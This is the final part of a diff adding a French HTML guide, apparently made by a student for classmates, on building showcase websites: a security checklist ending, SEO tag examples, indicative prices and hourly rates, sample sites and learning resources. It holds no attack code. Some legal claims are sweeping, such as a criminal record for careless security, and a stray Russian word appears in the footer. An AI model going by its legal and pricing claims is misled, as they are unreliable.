+                <tr>
+                    <td>Tokens CSRF</td>
+                    <td style="color:var(--warning)">⚠️ HAUTE</td>
+                </tr>
+                <tr>
+                    <td>Validation des formulaires</td>
+                    <td style="color:var(--warning)">⚠️ HAUTE</td>
+                </tr>
+                <tr>
+                    <td>Mettre à jour PHP régulièrement</td>
+                    <td style="color:var(--warning)">⚠️ HAUTE</td>
+                </tr>
+            </table>
+            
+            <h3>10.3 Ce qui peut arriver :</h3>
+            <div class="warning-block">
+                <h4>SCÉNARIO : TU NE FAIS PAS ATTENTION</h4>
+                <ol>
+                    <li>Pirate injecte du code sur ton site</li>
+                    <li>Il vole les données clients</li>
+                    <li>Il redirige ton domaine vers son site</li>
+                    <li>Tes clients se font avoir</li>
+                    <li>Tu as un <strong>PROCÈS</strong></li>
+                    <li>Tu payes une <strong>AMENDE</strong> (jusqu'à 4% du CA!)</li>
+                    <li>Ton client te poursuivre</li>
+                    <li>Tu as une mention au <strong>CASIER</strong></li>
+                </ol>
+            </div>
+        </section>
+        
+        <!-- SECTION 11 -->
+        <section id="seo">
+            <h2>11. SEO : comment être trouvé sur Google 🔍</h2>
+            
+            <h3>11.1 C'est quoi le SEO ?</h3>
+            <p><strong>SEO</strong> = Search Engine Optimization. C'est l'art d'être <strong>BIEN PLACÉ</strong> sur Google.</p>
+            <p style="font-size:1.3em;color:var(--success)">Plus tu es bien placé, plus tu as de clients !</p>
+            
+            <h3>11.2 Les points clés :</h3>
+            
+            <h4>1. Le TITRE de la page</h4>
+            <pre><code>&lt;title&gt;Mon Entreprise - Services de Plomberie à Paris&lt;/title&gt;</code></pre>
+            
+            <h4>2. La MÉTA description</h4>
+            <pre><code>&lt;meta name="description" content="Spécialiste en plomberie à Paris.
+Dépannage rapide, devis gratuit. Appelez-nous!"&gt;</code></pre>
+            
+            <h4>3. Les HEADERS</h4>
+            <pre><code>&lt;h1&gt;Plombier Professionnel à Paris&lt;/h1&gt;
+&lt;h2&gt;Mes Services&lt;/h2&gt;
+&lt;h2&gt;Dépannage Urgent&lt;/h2&gt;</code></pre>
+            
+            <h4>4. Le contenu TEXTUEL</h4>
+            <p>Google lit le texte pour comprendre ta page. Écris du <strong>VRAI contenu</strong> (pas que des images !)</p>
+            
+            <h4>5. Les Images optimisées</h4>
+            <pre><code>&lt;img src="plombier-paris.jpg" alt="Plombier professionnel à Paris" title="Mon plombier"&gt;</code></pre>
+            <p>L'attribut <strong>alt</strong> est <strong>Obligatoire</strong> !</p>
+            
+            <h3>11.3 Checker son SEO :</h3>
+            <ul>
+                <li><strong>Google Search Console</strong> (gratuit) : Comment Google voit ton site</li>
+                <li><strong>PageSpeed Insights</strong> (gratuit) : Vitesse du site</li>
+                <li><strong>Schema.org</strong> : Données structurées pour Google</li>
+            </ul>
+        </section>
+        
+        <!-- SECTION 12 -->
+        <section id="prix">
+            <h2>12. Prix et tarification 💰</h2>
+            
+            <h3>12.1 Comment calculer tes prix :</h3>
+            <table>
+                <tr>
+                    <th>Élément</th>
+                    <th>Prix indicatifs</th>
+                </tr>
+                <tr>
+                    <td>Site vitrine simple (5-10 pages)</td>
+                    <td>300€ - 800€</td>
+                </tr>
+                <tr>
+                    <td>Site vitrine avec CMS</td>
+                    <td>500€ - 1500€</td>
+                </tr>
+                <tr>
+                    <td>Site vitrine avec fonctionnalités</td>
+                    <td>1000€ - 3000€</td>
+                </tr>
+                <tr>
+                    <td>Maintenance mensuelle</td>
+                    <td>50€ - 200€/mois</td>
+                </tr>
+                <tr>
+                    <td>Hébergement + Domaine</td>
+                    <td>5€ - 15€/mois</td>
+                </tr>
+            </table>
+            
+            <h3>12.2 Estimer son temps :</h3>
+            <p><strong>Site simple :</strong> ~10-20 heures</p>
+            <ul>
+                <li>Analyse besoin client : 2h</li>
+                <li>Rédaction contenu : 4h</li>
+                <li>Intégration HTML/CSS : 6h</li>
+                <li>PHP/Formulaires : 4h</li>
+                <li>Tests : 2h</li>
+                <li>Révisions : 2h</li>
+            </ul>
+            
+            <h3>12.3 Tarif horaire :</h3>
+            <ul>
+                <li>Débutant : ~20€/heure</li>
+                <li>Intermédiaire : ~40€/heure</li>
+                <li>Expérimenté : ~60-80€/heure</li>
+            </ul>
+            
+            <h3>12.4 Ce qui est INCLUS :</h3>
+            <ul>
+                <li>✅ Structure HTML propre</li>
+                <li>✅ Design responsive</li>
+                <li>✅ Formulaire fonctionnel</li>
+                <li>✅ Optimisation SEO de base</li>
+                <li>✅ Mentions légales</li>
+                <li>✅ HTTPS (SSL)</li>
+                <li>✅ Tests</li>
+            </ul>
+            
+            <div class="alert alert-danger">
+                <strong>⚠️ IMPORTANT :</strong> Si tu n'es pas déclarer, tu ne peux PAS vendre au même prix qu'une vraie Agence !<br>
+                <strong>Déclare tes revenus</strong> (micro-BIC ou portage)
+            </div>
+        </section>
+        
+        <!-- SECTION 13 -->
+        <section id="exemples">
+            <h2>13. Exemples de sites que j'ai faits 📸</h2>
+            
+            <h3>13.1 Instant Photo Studio</h3>
+            <p> Voici un exemple de site vitrine :</p>
+            <ul>
+                <li>Page d'accueil avec Hero (grande image)</li>
+                <li>Section "À propos"</li>
+                <li>Section "Services"</li>
+                <li>Section "Galerie photos"</li>
+                <li>Section "Avis clients"</li>
+                <li>Formulaire de contact PHP</li>
+                <li>Footer avec mentions légales</li>
+            </ul>
+            <p><a href="https://vitrine.instant-photo-studio.fr" target="_blank" class="btn">👉 Voir le site</a></p>
+            
+            <h3>13.2 Maquette</h3>
+            <p><a href="https://maquette1.instant-photo-studio.fr" target="_blank" class="btn">👉 Voir la maquette</a></p>
+            
+            <h3>13.3 Ce que vous pouvez voir :</h3>
+            <ul>
+                <li>Structure propre (header → main → footer)</li>
+                <li>Design moderne et professionnel</li>
+                <li>Formulaire PHP fonctionnel</li>
+                <li>Images optimisées</li>
+                <li>Responsive (mobile OK)</li>
+                <li>HTTPS fonctionnel</li>
+            </ul>
+            <p style="color:var(--primary);font-weight:bold">Allez les regarder pour comprendre la structure d'un BON site vitrine !</p>
+        </section>
+        
+        <!-- SECTION 14 -->
+        <section id="plus-loin">
+            <h2>14. Pour aller plus loin 🚀</h2>
+            
+            <h3>14.1 Technologies à apprendre :</h3>
+            <table>
+                <tr>
+                    <th>Niveau</th>
+                    <th>Technologie</th>
+                    <th>À quoi ça sert</th>
+                </tr>
+                <tr>
+                    <td>★☆☆</td>
+                    <td>HTML/CSS</td>
+                    <td>Base du web</td>
+                </tr>
+                <tr>
+                    <td>★☆☆</td>
+                    <td>PHP</td>
+                    <td>Backend simple</td>
+                </tr>
+                <tr>
+                    <td>★★☆</td>
+                    <td>JavaScript</td>
+                    <td>Interactivité</td>
+                </tr>
+                <tr>
+                    <td>★★☆</td>
+                    <td>MySQL</td>
+                    <td>Base de données</td>
+                </tr>
+                <tr>
+                    <td>★★★</td>
+                    <td>React/Vue</td>
+                    <td>Frontend moderne</td>
+                </tr>
+                <tr>
+                    <td>★★★</td>
+                    <td>WordPress</td>
+                    <td>CMS prêt à utiliser</td>
+                </tr>
+            </table>
+            
+            <h3>14.2 Ressources gratuites :</h3>
+            <ul>
+                <li><strong>W3Schools</strong> (w3schools.com) - Cours interactifs</li>
+                <li><strong>MDN Web Docs</strong> - Référence officielle</li>
+                <li><strong>Grafikart</strong> (YouTube) - Tutos français</li>
+                <li><strong>OpenClassrooms</strong> - Cours gratuits</li>
+            </ul>
+            
+            <h3>14.3 Pour s'inspirer :</h3>
+            <ul>
+                <li><strong>Awwwards</strong> (awwwards.com) - Les plus beaux sites</li>
+                <li><strong>Dribbble</strong> (dribbble.com) - Design inspiration</li>
+                <li><strong>Pinterest</strong> - Idées graphiques</li>
+            </ul>
+        </section>
+        
+        <!-- SECTION 15 -->
+        <section id="contact" style="background: var(--dark);color:white">
+            <h2 style="color:white;border-color:white">15. Me Contacter 📱</h2>
+            
+            <div class="contact-box">
+                <h3>⚠️ C'EST TRES IMPORTANT !</h3>
+                <p>Si tu as le <strong>MOINDRE DOUTE</strong> sur quelque chose :</p>
+                <ul>
+                    <li>🚨 La Sécurité</li>
+                    <li>🚨 Un code que tu ne comprends pas</li>
+                    <li>🚨 Un client qui demande des choses légales</li>
+                    <li>🚨 Comment pricing ton travail</li>
+                    <li>🚨 N'importe quoi d'autre !</li>
+                </ul>
+                <p style="font-size:1.3em;margin-top:20px;font-weight:bold;color:#fbbf24">CONTACTEZ-MOI ! Je préfère vous aider que vous voir faire des bêtises !</p>
+            </div>
+            
+            <h3>Comment me joindd :</h3>
+            <ul>
+                <li>📱 <strong>Snapchat</strong> : [VOTRE-SNAP]</li>
+                <li>📸 <strong>Instagram</strong> : [VOTRE-INSTA]</li>
+                <li>📧 <strong>Email</strong> : [VOTRE-EMAIL]</li>
+                <li>📞 <strong>WhatsApp/Téléphone</strong> : [VOTRE-NUMERO]</li>
+            </ul>
+            
+            <h3>Ce que je propose :</h3>
+            <ul>
+                <li>✅ <strong>Aide gratuite</strong> - Posez-moi vos questions !</li>
+                <li>✅ <strong>Formation gratuite</strong> - Je peux vous former !</li>
+                <li>✅ <strong>Collaboration</strong> - Si vous bossez bien, vous pouvez bosser sur mes projets !</li>
+                <li>✅ <strong>Conseil</strong> - Avant de signer avec un client, CONSULTEZ-MOI !</li>
+            </ul>
+            
+            <div class="success-box" style="margin-top:30px">
+                <p style="font-size:1.2em">Un client mécontent = <strong>PROBLÈME</strong></p>
+                <p style="font-size:1.2em">Un client content = <strong>RECOMMANDATION = PLUS DE CLIENTS</strong></p>
+            </div>
+        </section>
+    </div>
+    
+    <!-- FOOTER -->
+    <footer>
+        <p style="font-size:1.3em;margin-bottom:20px">🎯 On готов à bosser ENSEMBLE si vous êtes motivés !</p>
+        <a href="#contact" class="btn btn-danger">Me Contacter</a>
+        <p style="margin-top:30px;opacity:0.7">Document créé pour les camarades de classe<br>Dernière mise à jour : Mai 2026</p>
+    </footer>
+</body>
+</html>
